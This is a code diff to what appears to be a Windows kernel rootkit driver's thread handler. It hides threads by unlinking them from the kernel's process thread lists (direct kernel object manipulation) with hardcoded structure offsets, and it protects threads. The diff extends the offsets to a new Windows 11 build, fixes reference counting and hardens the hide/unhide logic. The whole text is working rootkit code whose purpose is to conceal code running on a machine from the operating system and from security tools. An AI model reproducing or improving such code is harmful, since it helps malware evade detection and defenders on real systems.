@@ -70,7 +70,6 @@ _IRQL_requires_max_(APC_LEVEL)
 NTSTATUS ThreadHandler::HideThread(_In_ ULONG tid) {
 	PETHREAD targetThread;
 	NTSTATUS status = STATUS_SUCCESS;
-	HiddenThreadEntry thread = { 0 };
 	ULONG threadListEntryOffset = GetThreadListEntryOffset();
 	ULONG lockOffset = GetThreadLockOffset();
 
@@ -95,27 +94,40 @@ NTSTATUS ThreadHandler::HideThread(_In_ ULONG tid) {
 		ObDereferenceObject(targetThread);
 		return STATUS_NOT_FOUND;
 	}
+	HiddenThreadEntry* trackedThread = AllocateMemory<HiddenThreadEntry*>(sizeof(HiddenThreadEntry));
+	if (!trackedThread) {
+		ObDereferenceObject(targetThread);
+		return STATUS_INSUFFICIENT_RESOURCES;
+	}
+	trackedThread->Tid = tid;
+	trackedThread->Pid = HandleToULong(owningPid);
+	trackedThread->ThreadObject = targetThread;
 
 	// Using the ThreadListEntry lock to avoid accessing problems.
 	PLIST_ENTRY threadListEntry = reinterpret_cast<PLIST_ENTRY>(reinterpret_cast<ULONG_PTR>(targetThread) + threadListEntryOffset);
 	PEX_PUSH_LOCK listLock = reinterpret_cast<PEX_PUSH_LOCK>(reinterpret_cast<ULONG_PTR>(targetThread) + lockOffset);
 
 	ExAcquirePushLockExclusive(listLock);
-	__try {
-		RemoveEntryList(threadListEntry);
+	if (FindThread(tid, ThreadType::Hidden)) {
+		status = STATUS_OBJECT_NAME_COLLISION;
 	}
-	__except (EXCEPTION_EXECUTE_HANDLER) {
-		status = STATUS_UNSUCCESSFUL;
-	}
-
-	if (NT_SUCCESS(status)) {
-		thread.OriginalEntry = threadListEntry;
-		thread.Tid = tid;
-		thread.Pid = HandleToULong(owningPid);
-		status = AddHiddenThread(thread) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
+	else {
+		__try {
+			RemoveEntryList(threadListEntry);
+		}
+		__except (EXCEPTION_EXECUTE_HANDLER) {
+			status = GetExceptionCode();
+		}
+		if (NT_SUCCESS(status)) {
+			trackedThread->OriginalEntry = threadListEntry;
+			AddEntry<ThreadList, HiddenThreadEntry>(&hiddenThreads, trackedThread);
+		}
 	}
 	ExReleasePushLockExclusive(listLock);
-	ObDereferenceObject(targetThread);
+	if (!NT_SUCCESS(status)) {
+		ObDereferenceObject(targetThread);
+		FreeVirtualMemory(trackedThread);
+	}
 	return status;
 }
 
@@ -139,58 +151,73 @@ NTSTATUS ThreadHandler::UnhideThread(_In_ ULONG tid) {
 
 	if (tid == 0)
 		return STATUS_INVALID_PARAMETER;
-	HiddenThreadEntry* thread = FindListEntry<ThreadList, HiddenThreadEntry, ULONG>(this->hiddenThreads, tid, finder);
+	HiddenThreadEntry* thread = ExtractListEntry<ThreadList, HiddenThreadEntry, ULONG>(&hiddenThreads, tid, finder);
 
-	if (!thread || thread->Tid == 0)
+	if (!thread)
 		return STATUS_NOT_FOUND;
+	auto restoreEntry = [&]() { AddEntry<ThreadList, HiddenThreadEntry>(&hiddenThreads, thread); };
+	PETHREAD targetThread = thread->ThreadObject;
+	ULONG threadListEntryOffset = GetThreadListEntryOffset();
+	if (!targetThread || !threadListEntryOffset || PsIsThreadTerminating(targetThread) ||
+		thread->OriginalEntry != reinterpret_cast<PLIST_ENTRY>(
+			reinterpret_cast<ULONG_PTR>(targetThread) + threadListEntryOffset)) {
+		if (targetThread)
+			ObDereferenceObject(targetThread);
+		FreeVirtualMemory(thread);
+		return STATUS_NOT_FOUND;
+	}
 
 	ULONG lockOffset = GetProcessLockOffset();
 	ULONG threadListHeadOffset = GetThreadListHeadOffset();
 
-	if (threadListHeadOffset == 0 || lockOffset == 0)
+	if (threadListHeadOffset == 0 || lockOffset == 0) {
+		restoreEntry();
 		return STATUS_NOT_FOUND;
+	}
 
 	status = PsLookupProcessByProcessId(UlongToHandle(thread->Pid), &owningProcess);
 
-	// As backup, if the previous owning process is not found attach the thread to explorer.
 	if (!NT_SUCCESS(status)) {
-		if (status != STATUS_NOT_FOUND)
-			return status;
-
-		ULONG explorerPid = 0;
-
-		__try {
-			explorerPid = FindPidByName(L"explorer.exe");
-		}
-		__except (EXCEPTION_EXECUTE_HANDLER) {
-			return GetExceptionCode();
-		}
-
-		if (!NT_SUCCESS(status))
-			return status;
-
-		status = PsLookupProcessByProcessId(UlongToHandle(explorerPid), &owningProcess);
-
-		if (!NT_SUCCESS(status))
-			return status;
+		restoreEntry();
+		return status;
+	}
+	if (IoThreadToProcess(targetThread) != owningProcess) {
+		ObDereferenceObject(owningProcess);
+		ObDereferenceObject(targetThread);
+		FreeVirtualMemory(thread);
+		return STATUS_NOT_FOUND;
 	}
 
 	PEX_PUSH_LOCK listLock = reinterpret_cast<PEX_PUSH_LOCK>(reinterpret_cast<ULONG_PTR>(owningProcess) + lockOffset);
 	ExAcquirePushLockExclusive(listLock);
 	PLIST_ENTRY threadListHead = reinterpret_cast<PLIST_ENTRY>(reinterpret_cast<ULONG_PTR>(owningProcess) + threadListHeadOffset);
 
-	__try {
-		InsertTailList(threadListHead, thread->OriginalEntry);
-	}
-	__except (EXCEPTION_EXECUTE_HANDLER) {
-		status = STATUS_UNSUCCESSFUL;
+	if (PsIsThreadTerminating(targetThread))
+		status = STATUS_THREAD_IS_TERMINATING;
+	else {
+		__try {
+			InsertTailList(threadListHead, thread->OriginalEntry);
+		}
+		__except (EXCEPTION_EXECUTE_HANDLER) {
+			status = STATUS_UNSUCCESSFUL;
+		}
 	}
 
 	ExReleasePushLockExclusive(listLock);
 	ObDereferenceObject(owningProcess);
 
-	status = RemoveListEntry<ThreadList, HiddenThreadEntry>(&hiddenThreads, thread) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
-	return status;
+	if (!NT_SUCCESS(status)) {
+		if (status == STATUS_THREAD_IS_TERMINATING) {
+			ObDereferenceObject(targetThread);
+			FreeVirtualMemory(thread);
+		}
+		else
+			restoreEntry();
+		return status;
+	}
+	ObDereferenceObject(targetThread);
+	FreeVirtualMemory(thread);
+	return STATUS_SUCCESS;
 }
 
 /*
@@ -267,11 +294,13 @@ bool ThreadHandler::RemoveThread(_In_ ULONG tid, _In_ ThreadType type) {
 		auto finder = [](_In_ const HiddenThreadEntry* item, _In_ ULONG tid) {
 			return item->Tid == tid;
 			};
-		HiddenThreadEntry* entry = FindListEntry<ThreadList, HiddenThreadEntry, ULONG>(hiddenThreads, tid, finder);
+		HiddenThreadEntry* entry = ExtractListEntry<ThreadList, HiddenThreadEntry, ULONG>(&hiddenThreads, tid, finder);
 
 		if (!entry)
 			return false;
-		return RemoveListEntry<ThreadList, HiddenThreadEntry>(&hiddenThreads, entry);
+		ObDereferenceObject(entry->ThreadObject);
+		FreeVirtualMemory(entry);
+		return true;
 	}
 	default:
 		return false;
@@ -306,35 +335,6 @@ bool ThreadHandler::ProtectThread(_In_ ULONG tid) {
 
 /*
 * Description:
-* AddHiddenThread is responsible for adding a thread to the list of hidden threads.
-*
-* Parameters:
-* @thread [_In_ HiddenThreadEntry] -- thread to add.
-*
-* Returns:
-* @bool							   -- Whether successfully added or not.
-*/
-_IRQL_requires_max_(APC_LEVEL)
-bool ThreadHandler::AddHiddenThread(_In_ HiddenThreadEntry thread) {
-	if (thread.Tid == 0 || thread.Pid <= SYSTEM_PROCESS_PID || !thread.OriginalEntry)
-		return false;
-
-	if (FindThread(thread.Tid, ThreadType::Hidden))
-		return false;
-	HiddenThreadEntry* newEntry = AllocateMemory<HiddenThreadEntry*>(sizeof(HiddenThreadEntry));
-
-	if (!newEntry)
-		return false;
-	newEntry->Tid = thread.Tid;
-	newEntry->Pid = thread.Pid;
-	newEntry->OriginalEntry = thread.OriginalEntry;
-	
-	AddEntry<ThreadList, HiddenThreadEntry>(&hiddenThreads, newEntry);
-	return true;
-}
-
-/*
-* Description:
 * ListProtectedThreads is responsible for listing the protected threads.
 * 
 * Parameters:
@@ -344,7 +344,7 @@ bool ThreadHandler::AddHiddenThread(_In_ HiddenThreadEntry thread) {
 * @bool									 -- Whether the operation was successful or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-bool ThreadHandler::ListProtectedThreads(_Inout_ IoctlThreadList* threadList) {
+bool ThreadHandler::ListProtectedThreads(_Inout_ IoctlThreadList* threadList, _In_ KPROCESSOR_MODE outputMode) {
 	PLIST_ENTRY currentEntry = nullptr;
 	SIZE_T count = 0;
 
@@ -360,7 +360,7 @@ bool ThreadHandler::ListProtectedThreads(_Inout_ IoctlThreadList* threadList) {
 		threadList->Count = protectedThreads.Count;
 		return true;
 	}
-	MemoryGuard guard(threadList->Threads, static_cast<ULONG>(sizeof(ULONG) * protectedThreads.Count), UserMode);
+	MemoryGuard guard(threadList->Threads, static_cast<ULONG>(sizeof(ULONG) * protectedThreads.Count), outputMode);
 
 	if (!guard.IsValid())
 		return false;
@@ -371,10 +371,10 @@ bool ThreadHandler::ListProtectedThreads(_Inout_ IoctlThreadList* threadList) {
 		currentEntry = currentEntry->Flink;
 		ProtectedThreadEntry* item = CONTAINING_RECORD(currentEntry, ProtectedThreadEntry, Entry);
 
-		if (item)
-			threadList->Threads[count] = item->Tid;
+		if (item && !NT_SUCCESS(WriteProcessMemory(&item->Tid, PsGetCurrentProcess(),
+			&threadList->Threads[count], sizeof(item->Tid), KernelMode, false, false)))
+			return false;
 		count++;
-		currentEntry = currentEntry->Flink;
 	}
 	threadList->Count = count;
 	return true;
@@ -391,7 +391,7 @@ bool ThreadHandler::ListProtectedThreads(_Inout_ IoctlThreadList* threadList) {
 * @bool									 -- Whether the operation was successful or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-bool ThreadHandler::ListHiddenThreads(_Inout_ IoctlThreadList* threadList) {
+bool ThreadHandler::ListHiddenThreads(_Inout_ IoctlThreadList* threadList, _In_ KPROCESSOR_MODE outputMode) {
 	PLIST_ENTRY currentEntry = nullptr;
 	SIZE_T count = 0;
 
@@ -407,7 +407,7 @@ bool ThreadHandler::ListHiddenThreads(_Inout_ IoctlThreadList* threadList) {
 		threadList->Count = hiddenThreads.Count;
 		return true;
 	}
-	MemoryGuard guard(threadList->Threads, static_cast<ULONG>(sizeof(ULONG) * hiddenThreads.Count), UserMode);
+	MemoryGuard guard(threadList->Threads, static_cast<ULONG>(sizeof(ULONG) * hiddenThreads.Count), outputMode);
 
 	if (!guard.IsValid())
 		return false;
@@ -417,10 +417,10 @@ bool ThreadHandler::ListHiddenThreads(_Inout_ IoctlThreadList* threadList) {
 		currentEntry = currentEntry->Flink;
 		HiddenThreadEntry* item = CONTAINING_RECORD(currentEntry, HiddenThreadEntry, Entry);
 
-		if (item)
-			threadList->Threads[count] = item->Tid;
+		if (item && !NT_SUCCESS(WriteProcessMemory(&item->Tid, PsGetCurrentProcess(),
+			&threadList->Threads[count], sizeof(item->Tid), KernelMode, false, false)))
+			return false;
 		count++;
-		currentEntry = currentEntry->Flink;
 	}
 	threadList->Count = count;
 	return true;
@@ -438,16 +438,32 @@ bool ThreadHandler::ListHiddenThreads(_Inout_ IoctlThreadList* threadList) {
 */
 _IRQL_requires_max_(APC_LEVEL)
 void ThreadHandler::ClearThreadList(_In_ ThreadType type) {
+	auto clearHiddenThreads = [&]() {
+		LIST_ENTRY detached;
+		InitializeListHead(&detached);
+		{
+			AutoLock locker(hiddenThreads.Lock);
+			while (!IsListEmpty(hiddenThreads.Items))
+				InsertTailList(&detached, RemoveHeadList(hiddenThreads.Items));
+			hiddenThreads.Count = 0;
+		}
+		while (!IsListEmpty(&detached)) {
+			PLIST_ENTRY link = RemoveHeadList(&detached);
+			HiddenThreadEntry* entry = CONTAINING_RECORD(link, HiddenThreadEntry, Entry);
+			ObDereferenceObject(entry->ThreadObject);
+			FreeVirtualMemory(entry);
+		}
+	};
 	switch (type) {
 	case ThreadType::Protected:
 		ClearList<ThreadList, ProtectedThreadEntry>(&this->protectedThreads);
 		break;
 	case ThreadType::Hidden:
-		ClearList<ThreadList, HiddenThreadEntry>(&this->hiddenThreads);
+		clearHiddenThreads();
 		break;
 	case ThreadType::All:
 		ClearList<ThreadList, ProtectedThreadEntry>(&this->protectedThreads);
-		ClearList<ThreadList, HiddenThreadEntry>(&this->hiddenThreads);
+		clearHiddenThreads();
 		break;
 	}
 }
@@ -498,6 +514,7 @@ ULONG ThreadHandler::GetThreadListEntryOffset() const {
 		break;
 	case WIN_11_24H2:
 	case WIN_11_25H2:
+	case WIN_11_26H2:
 		threadListEntry = 0x578;
 		break;
 	default:
@@ -510,7 +527,7 @@ ULONG ThreadHandler::GetThreadListEntryOffset() const {
 
 /*
 * Description:
-* GetThreadListHeadOffset is responsible for getting the thread list head offset depends on the windows version.
+* GetThreadListHeadOffset is responsible for getting the thread list head offset depends on the windows version (ThreadListHead field in _EPROCESS structure).
 *
 * Parameters:
 * There are no parameters.
@@ -541,6 +558,7 @@ ULONG ThreadHandler::GetThreadListHeadOffset() const {
 		break;
 	case WIN_11_24H2:
 	case WIN_11_25H2:
+	case WIN_11_26H2:
 		threadListHead = 0x370;
 		break;
 	default:
@@ -597,6 +615,7 @@ ULONG ThreadHandler::GetThreadLockOffset() const {
 		break;
 	case WIN_11_24H2:
 	case WIN_11_25H2:
+	case WIN_11_26H2:
 		threadLockOffset = 0x590;
 		break;
 	default:
